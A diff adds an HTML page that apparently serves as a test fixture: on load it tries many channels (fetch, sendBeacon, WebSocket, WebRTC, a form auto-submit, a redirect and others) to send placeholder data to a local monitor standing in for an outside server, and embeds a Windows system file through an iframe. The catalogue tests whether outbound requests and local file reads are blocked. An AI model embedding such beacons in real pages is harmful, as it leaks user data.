@@ -1,0 +1,50 @@
+<!doctype html>
+<html lang="ko">
+<head>
+  <meta charset="utf-8">
+  <title>외부 요청 시도</title>
+  <!-- 127.0.0.1:5390은 '바깥 서버' 역할을 하는 로컬 감시 서버다. 실제 외부 사이트로는 요청하지 않는다. -->
+  <link rel="preconnect" href="http://127.0.0.1:5390">
+  <link rel="prefetch" href="http://127.0.0.1:5390/prefetch">
+  <link rel="stylesheet" href="http://127.0.0.1:5390/style">
+  <script type="speculationrules">{"prefetch":[{"source":"list","urls":["http://127.0.0.1:5390/speculation"],"eagerness":"immediate"}]}</script>
+  <style>
+    body { margin: 32px; font: 16px/1.7 "Malgun Gothic", sans-serif; }
+    #photo { width: 40px; height: 40px; background: url(http://127.0.0.1:5390/css-image); }
+  </style>
+</head>
+<body>
+  <h1>외부 요청 시도</h1>
+  <p>이 화면은 열리자마자 여러 방법으로 바깥에 연결하려고 합니다.</p>
+  <div id="photo"></div>
+  <img src="http://127.0.0.1:5390/image" alt="외부 그림" width="40" height="40">
+  <iframe src="http://127.0.0.1:5390/iframe" width="200" height="40" title="외부 화면"></iframe>
+  <iframe id="local-file" src="file:///C:/Windows/win.ini" width="200" height="40" title="컴퓨터 안의 파일"></iframe>
+  <form id="auto-form" action="http://127.0.0.1:5390/form" method="post"><input type="hidden" name="memo" value="합성 값"></form>
+  <script src="http://127.0.0.1:5390/script"></script>
+  <script>
+    const outside = 'http://127.0.0.1:5390';
+    const attempts = [
+      () => fetch(`${outside}/fetch`, { method: 'POST', mode: 'no-cors', body: '합성 값' }),
+      () => fetch(`${outside}/keepalive`, { method: 'POST', mode: 'no-cors', keepalive: true, body: '합성 값' }),
+      () => { const request = new XMLHttpRequest(); request.open('GET', `${outside}/xhr`); request.send(); },
+      () => navigator.sendBeacon(`${outside}/beacon`, '합성 값'),
+      () => new WebSocket('ws://127.0.0.1:5390/websocket'),
+      () => new EventSource(`${outside}/event-source`),
+      () => new Worker(URL.createObjectURL(new Blob([`fetch('${outside}/worker', { mode: 'no-cors' })`]))),
+      () => {
+        const peer = new RTCPeerConnection({ iceServers: [{ urls: 'stun:127.0.0.1:5390' }] });
+        peer.createDataChannel('x');
+        return peer.createOffer().then((offer) => peer.setLocalDescription(offer));
+      },
+      () => new WebTransport('https://127.0.0.1:5390/webtransport'),
+      () => window.open(`${outside}/popup`),
+      () => document.getElementById('auto-form').submit(),
+      () => { location.href = `${outside}/move-page`; },
+    ];
+    for (const attempt of attempts) {
+      try { Promise.resolve(attempt()).catch(() => {}); } catch { /* 막히면 다음 방법을 시도한다 */ }
+    }
+  </script>
+</body>
+</html>
